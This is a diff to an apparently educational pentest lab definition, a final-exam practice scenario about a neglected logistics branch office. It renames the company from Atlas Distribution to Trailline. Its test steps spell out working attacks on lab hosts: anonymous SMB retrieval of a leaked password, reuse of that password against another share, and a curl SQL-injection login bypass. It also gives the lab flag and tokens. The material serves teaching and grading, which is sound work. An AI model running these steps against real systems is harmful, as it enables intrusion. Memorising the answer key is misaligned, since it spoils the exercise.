@@ -1,4 +1,4 @@
-title: Atlas Distribution - Final Exam Practice
+title: Trailline - Final Exam Practice
 category: assessment
 difficulty: advanced
 estimated_time: 180
@@ -21,7 +21,7 @@ learning_concepts:
   - "security assessment"
   - "evidence collection"
   - "reporting"
-  - "atlas distribution - final exam practice"
+  - "trailline distribution - final exam practice"
   - "discover all in-scope hosts on the branch"
 competency_tags:
   - "assessment.final_branch_office_practice"
@@ -63,14 +63,14 @@ week: 15
 flag: "OCR{atl4s_h4rv3st_3xc3l}"
 
 scenario: |
-  Atlas Distribution is a mid-size logistics company with twelve regional branches.
-  Three years ago, Atlas acquired a smaller competitor and inherited the Corpus
+  Trailline is a mid-size logistics company with twelve regional branches.
+  Three years ago, Trailline acquired a smaller competitor and inherited the Corpus
   Christi branch office. The branch was supposed to be folded into corporate IT
   but never was. The only branch IT admin left in 2025 and was never replaced.
   Headquarters now wants a pentest to quantify the residual risk before they
   decommission the site.
 
-  Atlas Distribution is your final exam practice. If you can clear this lab
+  Trailline is your final exam practice. If you can clear this lab
   without assistance from the workbook then you are ready for the final exam.
   The final exam exercise will be closed book/notes.
 
@@ -134,7 +134,7 @@ topology:
       access: "direct"
 
 troubleshooting: "If the target is unreachable, confirm the lab is running and use the hostname shown in the exercise. If a command returns an unexpected error, check the port, path, and credentials before assuming the technique failed. Report a persistent technical failure to the instructor so it is not mistaken for learning difficulty."
-defensive_takeaways: "Disable unused services, enforce key-based SSH with least privilege, and alert on unexpected authentication or command execution. In this lab, apply that to atlas distribution - final exam practice and record the evidence before recommending the fix."
+defensive_takeaways: "Disable unused services, enforce key-based SSH with least privilege, and alert on unexpected authentication or command execution. In this lab, apply that to trailline distribution - final exam practice and record the evidence before recommending the fix."
 test:
   steps:
     - name: "SMB port responds"
@@ -153,12 +153,12 @@ test:
       timeout: 15
 
     - name: "Handover doc leaks dispatch_svc credentials"
-      command: "smbclient //{target.branch-fs}/branch-shared -N -c 'get IT_Handover_Notes.txt /tmp/atlas_handover.txt' 2>&1 && grep -o 'B4ckup_Atl4s_2024#' /tmp/atlas_handover.txt"
+      command: "smbclient //{target.branch-fs}/branch-shared -N -c 'get IT_Handover_Notes.txt /tmp/trailline_handover.txt' 2>&1 && grep -o 'B4ckup_Atl4s_2024#' /tmp/trailline_handover.txt"
       expect: "B4ckup_Atl4s_2024#"
       timeout: 15
 
     - name: "Token 2 retrievable from dispatch-backups with creds"
-      command: "smbclient //{target.branch-fs}/dispatch-backups -U dispatch_svc%B4ckup_Atl4s_2024# -c 'get branch_status_report.txt /tmp/atlas_status.txt' 2>&1 && grep -o 'token=h4rv3st' /tmp/atlas_status.txt"
+      command: "smbclient //{target.branch-fs}/dispatch-backups -U dispatch_svc%B4ckup_Atl4s_2024# -c 'get branch_status_report.txt /tmp/trailline_status.txt' 2>&1 && grep -o 'token=h4rv3st' /tmp/trailline_status.txt"
       expect: "token=h4rv3st"
       timeout: 15
 
@@ -173,7 +173,7 @@ test:
       timeout: 15
 
     - name: "SQLi bypass on staff portal yields token 3"
-      command: "curl -s -c /tmp/atlas_jar -b /tmp/atlas_jar -L -d \"username=admin&password=anything' OR '1'='1\" http://{target.branch-portal}/staff-portal/login | grep -o 'token=3xc3l'"
+      command: "curl -s -c /tmp/trailline_jar -b /tmp/trailline_jar -L -d \"username=admin&password=anything' OR '1'='1\" http://{target.branch-portal}/staff-portal/login | grep -o 'token=3xc3l'"
       expect: "token=3xc3l"
       timeout: 20
 
